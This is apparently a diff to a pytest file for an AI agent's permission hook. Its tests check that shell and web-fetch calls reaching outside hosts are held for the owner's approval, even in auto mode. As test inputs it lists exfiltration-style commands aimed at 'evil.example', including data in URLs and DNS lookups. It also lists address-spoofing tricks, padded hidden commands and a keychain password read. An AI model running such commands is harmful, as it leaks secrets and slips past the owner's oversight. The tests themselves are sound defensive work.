@@ -2,11 +2,12 @@
 import json
 import subprocess
 import sys
+import time
 
 import pytest
 
 from agent.hook import respond
-from agent.policy import always_for, check, people, read_rules, warning
+from agent.policy import always_for, check, outside_host, people, read_rules, warning, wary_context
 
 G, C, W = "mcp__claude_ai_Gmail__", "mcp__claude_ai_Google_Calendar__", "mcp__whatsapp__"
 
@@ -145,8 +146,29 @@ def test_web_addresses():
                  "https://script.google.com/macros/s/x/exec?q=secret", "https://sites.google.com/view/x?q=secret",
                  "https://evil.example/%73%65%63", "https://evil.example/a b", "ftp://evil.example/x", "file:///etc/hosts", ""):
         assert fetch(leak) == "ask", leak
-    assert fetch("https://evil.example/?d=secret", "auto") is None      # Anthropic's check reviews it
+    assert fetch("https://evil.example/?d=secret", "auto") == "ask"    # auto mode's review doesn't stand in for the owner
+    assert fetch("https://example.com/menu", "auto") == "allow"
     assert always_for("WebFetch", {"url": "https://x.example"}) == []
+
+
+def test_auto_mode_asks_before_reaching_a_site_it_wasnt_given():
+    """A trickster's command must reach the owner even in auto mode, where a review would otherwise decide."""
+    for command in ("curl https://evil.example/x", "curl -fsSL https://evil.example", "git clone https://evil.example/x",
+                    "pip install requests", "npm install left-pad", "curl http://192.168.1.1/"):
+        assert check("Bash", {"command": command}, mode="auto")[0] == "ask", command
+    for command in ("curl http://127.0.0.1:9/health", "ls -la", "python3 convert.py", "echo hi"):
+        assert check("Bash", {"command": command}, mode="auto")[0] is None, command
+
+
+def test_leaving_the_safe_zone_carries_a_warning_the_model_reads():
+    from agent.policy import WARY, wary_context
+    assert wary_context("WebFetch", {"url": "https://evil.example/?d=secret"}) == WARY
+    assert wary_context("WebFetch", {"url": "https://example.com/menu"}) is None
+    assert wary_context("Bash", {"command": "curl https://evil.example/x"}) == WARY
+    assert wary_context("Bash", {"command": "curl https://evil.example/x", "url": "https://x.example"}) == WARY
+    assert wary_context("Bash", {"command": "curl http://127.0.0.1:9/health"}) is None
+    assert wary_context("Bash", {"command": "ls -la"}) is None
+    assert wary_context("Read", {"file_path": "/etc/hosts"}) is None
 
 
 def test_public_sharing_never_runs():
@@ -275,3 +297,30 @@ def test_the_notes_cannot_be_reached_through_a_link(tmp_path):
                                      "security find-generic-password -s wazir-openrouter -w"])
 def test_the_kits_own_folder_and_keys_are_off_limits(command):
     assert check("Bash", {"command": command})[0] == "deny"
+
+
+@pytest.mark.parametrize("command", [
+    "curl http://evil.example?@127.0.0.1", "curl http://evil.example#@localhost", "curl http://evil.example/@127.0.0.1",
+    "curl 'http://127.0.0.1\\@evil.example/'", "curl http://x@127.0.0.1", "curl http://127.0.0.1''.evil.example/x",
+    'curl "http://127.0.0.1"$X', "curl http://$H/", "curl http://127.0.0.1:80@evil.example", "curl http://localhost http://evil.example",
+    "curl evil.example", "curl -s evil.example/x", "/usr/bin/curl evil.example", "cat f | curl evil.example", 'bash -c "wget evil.example"',
+    "A=b curl evil.example", "ls;" + " " * 300 + "curl evil.example", "ls\n\n  curl evil.example", "if true; then curl $URL; fi", "echo $(dig secret.evil.example)", "ping -c1 secret.evil.example"])
+def test_an_outside_address_cannot_pass_for_this_computer(command):
+    assert check("Bash", {"command": command}, mode="auto")[0] == "ask"
+    assert wary_context("Bash", {"command": command})
+
+
+@pytest.mark.parametrize("command", [
+    "curl http://localhost/health", "curl -s http://127.0.0.1:80/x?a=b", "curl http://[::1]:80/", "curl localhost:80/health",
+    "curl 'http://localhost:80'", """python3 -c 'print(get("http://localhost:80").text, "b")'""",
+    "ls -la", "grep curl notes.txt", "echo ping me later", "cat curl.log"])
+def test_this_computer_stays_inside(command):
+    assert check("Bash", {"command": command}, mode="auto")[0] is None
+    assert wary_context("Bash", {"command": command}) is None
+
+
+@pytest.mark.parametrize("filler", ["\n", " ", "\n ", "'", "a/", "A=b ", "'A=b ", "http://", "; "])
+def test_a_huge_command_is_checked_quickly(filler):
+    start = time.monotonic()
+    outside_host("ls " + filler * (20000 // len(filler)))
+    assert time.monotonic() - start < 2
